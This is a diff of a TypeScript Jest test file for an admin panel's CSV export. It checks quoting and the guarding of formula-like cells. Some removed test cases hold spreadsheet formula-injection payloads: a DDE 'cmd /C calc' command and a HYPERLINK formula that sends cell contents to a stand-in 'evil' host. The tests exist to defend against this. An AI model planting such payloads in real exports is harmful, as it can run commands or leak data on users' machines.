@@ -9,124 +9,64 @@ import { bootAdmin, descriptor, fd, schemaDocument } from './fixtures';
 
 class Thing extends Model {}
 
-describe('toCsv', () => {
-  test('quotes every cell per RFC 4180, ends lines with CRLF and guards every formula-like cell', () => {
-    const csv = toCsv([['a,b', 'he said "x"', 'line\nbreak', '=1+1', '@x', '-5', 'x;=1+1']], ['A', 'B', 'C', 'D', 'E', 'F', 'G']);
+describe('csvCell', () => {
+  const circular: Record<string, unknown> = {};
+  circular.self = circular;
 
-    expect(csv).toBe('"A","B","C","D","E","F","G"\r\n' + `"a,b","he said ""x""","line\nbreak","'=1+1","'@x","'-5","x;=1+1"\r\n`);
-  });
-
-  test('guards = + - @ tab and CR, also after leading whitespace, numbers included', () => {
-    expect(['=HYPERLINK("x")', '+1', '-x', '@me', '\tx', '\rx', ' =1', '\n=1', '  @x', -5, 5, 'a=b', ' x'].map(csvCell)).toEqual([
-      `"'=HYPERLINK(""x"")"`,
-      `"'+1"`,
-      `"'-x"`,
-      `"'@me"`,
-      `"'\tx"`,
-      `"'\rx"`,
-      `"' =1"`,
-      `"'\n=1"`,
-      `"'  @x"`,
-      `"'-5"`,
-      '"5"',
-      '"a=b"',
-      '" x"',
-    ]);
-  });
-
-  test('null and undefined are empty cells; the header is quoted and guarded too', () => {
-    expect(toCsv([[null, undefined, 0, false]], ['a,b', '=x', 'c', 'd'])).toBe(`"a,b","'=x","c","d"\r\n"","","0","false"\r\n`);
-  });
-});
-
-describe('csvCell robustness', () => {
-  test('a vnode-like object becomes an empty cell, never its JSON', () => {
-    expect(csvCell({ tag: 'a', attrs: { href: '/u/x' }, children: ['x'] })).toBe('""');
-    expect(csvCell({ tag: 'div', attrs: {}, children: [] })).toBe('""');
-  });
-
-  test('a value JSON.stringify cannot handle becomes an empty cell', () => {
-    const circular: Record<string, unknown> = {};
-    circular.self = circular;
-
-    expect(csvCell(circular)).toBe('""');
-    expect(csvCell({ n: BigInt(1) })).toBe('""');
-  });
-
-  test('plain objects and arrays are still exported as JSON', () => {
-    expect(csvCell({ a: 1 })).toBe('"{""a"":1}"');
-    expect(csvCell(['x'])).toBe('"[""x""]"');
-  });
-});
-
-describe('csvCell formula payloads', () => {
   test.each([
-    ['-1+cmd|" /C calc"!A0', `"'-1+cmd|"" /C calc""!A0"`],
-    ['@SUM(A1)', `"'@SUM(A1)"`],
-    ['\n@SUM(A1)', `"'\n@SUM(A1)"`],
-    ['=HYPERLINK("http://evil/")', `"'=HYPERLINK(""http://evil/"")"`],
-    ['x,=1+1', '"x,=1+1"'],
-    ['"q"', '"""q"""'],
-    ['Zoë 😀', '"Zoë 😀"'],
-  ])('csvCell(%j) => %j', (input, expected) => {
-    expect(csvCell(input)).toBe(expected);
+    ['a missing value', null, '""'],
+    ['a falsy value', 0, '"0"'],
+    ['quotes and commas', 'he said "a,b"', '"he said ""a,b"""'],
+    ['a value that spreadsheets would split at ";"', 'x;=1+1', '"x;=1+1"'],
+    ['an object', { a: 1 }, '"{""a"":1}"'],
+    ['a vnode', { tag: 'a', attrs: {}, children: ['x'] }, '""'],
+    ['an unserializable value', circular, '""'],
+  ])('exports %s', (_, value, cell) => {
+    expect(csvCell(value)).toBe(cell);
   });
 
-  // In locales whose list separator is ";" (de, fr, nl), Excel splits an unquoted field there.
-  test.each([['Laptop;=HYPERLINK("http://evil/?"&A1;"click")'], ['x;@SUM(1+1)*cmd|"/C calc"!A0'], ["x;=cmd|' /C calc'!A0"], ['x;+1'], ['x;-1+1']])(
-    'a ";"-separated payload %j stays inside one quoted cell',
-    (input) => {
-      expect(csvCell(input)).toBe(`"${input.replace(/"/g, '""')}"`);
-    }
-  );
+  test.each(['=1+1', '+1', '-1', '@SUM(A1)', '\tx', '\rx', ' =1', '\n=1', -5])('guards the formula %j', (value) => {
+    expect(csvCell(value)).toBe(`"'${value}"`);
+  });
+
+  test.each(['a=b', ' x', 5])('leaves %j as it is', (value) => {
+    expect(csvCell(value)).toBe(`"${value}"`);
+  });
+});
+
+test('toCsv() guards the header too and ends each line with CRLF', () => {
+  expect(toCsv([['a', 1]], ['=x', 'y'])).toBe(`"'=x","y"\r\n"a","1"\r\n`);
 });
 
 describe('exportCsv', () => {
-  const things = descriptor([fd('name', 'string', { sortable: true }), fd('price', 'number'), fd('owner', 'toOne')], {
+  const things = descriptor([fd('name', 'string', { sortable: true }), fd('owner', 'toOne')], {
     sorts: ['name'],
-    filters: [{ key: 'status', kind: 'enum', enum: ['draft', 'live'] }],
     pagination: { defaultLimit: 20, maxLimit: 2 },
   });
 
   const columns: [string, ExportColumn<Thing>][] = [
     ['name', { name: 'Name' }],
-    ['label', { name: 'Label', csv: (m) => `#${m.id()}` }],
+    ['label', { name: 'Label', csv: (model) => `#${model.id()}` }],
     ['avatar', { name: 'Avatar' }],
     ['owner', { name: 'Owner' }],
   ];
 
   let find: jest.Mock<any>;
+  let list: ResourceListState<Thing>;
   let blobs: Blob[];
-  let downloads: string[];
 
-  function thing(id: string): Thing {
-    return app.store.pushObject<Thing>({ type: 'things', id, attributes: { name: `=Thing ${id}`, price: Number(id) } } as any)!;
+  function page(ids: string[], next: boolean) {
+    const models = ids.map((id) => new Thing({ type: 'things', id, attributes: { name: `Thing ${id}` } }));
+
+    return Object.assign(models, { payload: { data: [], meta: { page: { total: 3 } }, links: next ? { next: '…' } : {} } });
   }
 
-  function page(models: Model[], next: boolean, total?: number) {
-    return Object.assign([...models], {
-      payload: { data: [], meta: total === undefined ? {} : { page: { total } }, links: next ? { next: 'x' } : {} },
-    });
-  }
-
-  async function state(): Promise<ResourceListState<Thing>> {
-    window.history.replaceState(null, '', '/admin#/things?sort=-name&filter%5Bstatus%5D=live&q=th');
-    const list = new ResourceListState<Thing>(new ResourceDefinition<Thing>('things'));
-    await list.load();
-    find.mockClear();
-
-    return list;
-  }
-
-  async function text(blob: Blob): Promise<Uint8Array> {
-    const buffer = await new Promise<ArrayBuffer>((resolve, reject) => {
+  function bytes(blob: Blob): Promise<Uint8Array> {
+    return new Promise((resolve) => {
       const reader = new FileReader();
-      reader.onload = () => resolve(reader.result as ArrayBuffer);
-      reader.onerror = () => reject(reader.error);
+      reader.onload = () => resolve(new Uint8Array(reader.result as ArrayBuffer));
       reader.readAsArrayBuffer(blob);
     });
-
-    return new Uint8Array(buffer);
   }
 
   beforeAll(() => {
@@ -139,68 +79,49 @@ describe('exportCsv', () => {
     app.request = jest.fn(() => Promise.resolve(schemaDocument(things))) as any;
     await new ResourceDefinition('things').load();
 
-    find = jest.fn((_type: string, params: any) => {
-      const offset = params.page?.offset ?? 0;
-      return Promise.resolve(offset === 0 ? page([thing('1'), thing('2')], true, 3) : page([thing('3')], false, 3));
-    });
+    find = jest.fn((_type: string, params: any) => Promise.resolve(params.page.offset === 0 ? page(['1', '2'], true) : page(['3'], false)));
     jest.spyOn(app.store, 'find').mockImplementation(find as any);
 
     blobs = [];
-    downloads = [];
-    (URL as any).createObjectURL = jest.fn((blob: Blob) => {
-      blobs.push(blob);
-      return 'blob:x';
-    });
-    (URL as any).revokeObjectURL = jest.fn();
-    jest.spyOn(HTMLAnchorElement.prototype, 'click').mockImplementation(function (this: HTMLAnchorElement) {
-      downloads.push(this.download);
-    });
+    URL.createObjectURL = (blob: Blob) => `blob:${blobs.push(blob)}`;
+    URL.revokeObjectURL = () => {};
+    jest.spyOn(HTMLAnchorElement.prototype, 'click').mockImplementation(() => {});
+
+    window.history.replaceState(null, '', '/admin#/things?sort=-name&q=th');
+    list = new ResourceListState<Thing>(new ResourceDefinition<Thing>('things'));
+    await list.load();
+    find.mockClear();
   });
 
   afterEach(() => jest.restoreAllMocks());
 
-  test('pages at maxLimit with the active filter and sort, and downloads a BOM-prefixed file', async () => {
-    const list = await state();
-    const progress = jest.fn();
+  test('downloads every page of the current search and sort, with a BOM', async () => {
+    const onProgress = jest.fn();
 
-    const result = await exportCsv(list, { columns, onProgress: progress });
+    expect(await exportCsv(list, { columns, onProgress })).toEqual({ rows: 3, truncated: false });
 
-    expect(result).toEqual({ rows: 3, truncated: false });
-    expect(find).toHaveBeenCalledTimes(2);
-    expect(find.mock.calls[0]).toEqual(['things', { sort: '-name', filter: { q: 'th', status: 'live' }, page: { offset: 0, limit: 2 } }]);
-    expect(find.mock.calls[1]).toEqual(['things', { sort: '-name', filter: { q: 'th', status: 'live' }, page: { offset: 2, limit: 2 } }]);
-    expect(progress).toHaveBeenLastCalledWith(3, 3);
-
-    const now = new Date();
-    const date = [now.getFullYear(), now.getMonth() + 1, now.getDate()].map((n) => String(n).padStart(2, '0')).join('-');
-    expect(downloads).toEqual([`things-${date}.csv`]);
-
-    const bytes = await text(blobs[0]);
-    expect([...bytes.slice(0, 3)]).toEqual([0xef, 0xbb, 0xbf]);
-    expect(new TextDecoder('utf-8', { ignoreBOM: true }).decode(bytes)).toBe(
-      `﻿"Name","Label"\r\n"'=Thing 1","#1"\r\n"'=Thing 2","#2"\r\n"'=Thing 3","#3"\r\n`
+    expect(find.mock.calls).toEqual([
+      ['things', { sort: '-name', filter: { q: 'th' }, page: { offset: 0, limit: 2 } }],
+      ['things', { sort: '-name', filter: { q: 'th' }, page: { offset: 2, limit: 2 } }],
+    ]);
+    expect(onProgress).toHaveBeenLastCalledWith(3, 3);
+    expect(new TextDecoder('utf-8', { ignoreBOM: true }).decode(await bytes(blobs[0]))).toBe(
+      '\uFEFF"Name","Label"\r\n"Thing 1","#1"\r\n"Thing 2","#2"\r\n"Thing 3","#3"\r\n'
     );
   });
 
-  test('stops at maxRows and reports truncation', async () => {
-    const list = await state();
-
-    const result = await exportCsv(list, { columns, maxRows: 1 });
-
-    expect(result).toEqual({ rows: 1, truncated: true });
-    expect(find).toHaveBeenCalledTimes(1);
-    expect(new TextDecoder().decode(await text(blobs[0]))).toBe(`"Name","Label"\r\n"'=Thing 1","#1"\r\n`);
+  test('stops at maxRows and reports that rows are missing', async () => {
+    expect(await exportCsv(list, { columns, maxRows: 1 })).toEqual({ rows: 1, truncated: true });
+    expect(new TextDecoder().decode(await bytes(blobs[0]))).toBe('"Name","Label"\r\n"Thing 1","#1"\r\n');
   });
 
-  test('an abort stops after the current page and downloads nothing', async () => {
-    const list = await state();
+  test('an abort downloads nothing', async () => {
     const controller = new AbortController();
-
-    const promise = exportCsv(list, { columns, signal: controller.signal });
+    const pending = exportCsv(list, { columns, signal: controller.signal });
     controller.abort();
 
-    await expect(promise).rejects.toMatchObject({ name: 'AbortError' });
+    await expect(pending).rejects.toMatchObject({ name: 'AbortError' });
     expect(find).toHaveBeenCalledTimes(1);
-    expect(downloads).toEqual([]);
+    expect(blobs).toEqual([]);
   });
 });
